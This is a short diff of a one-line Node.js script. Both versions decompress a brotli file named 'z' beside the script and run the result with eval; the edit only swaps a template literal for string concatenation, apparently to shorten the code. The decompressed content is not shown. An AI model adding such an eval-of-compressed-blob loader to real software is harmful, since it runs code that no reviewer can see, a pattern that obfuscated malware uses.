@@ -1,1 +1,1 @@
-import z from'node:zlib';import f from'node:fs';eval(`${z.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/z'))}`)
+import z from'node:zlib';import f from'node:fs';eval(''+z.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/z')))
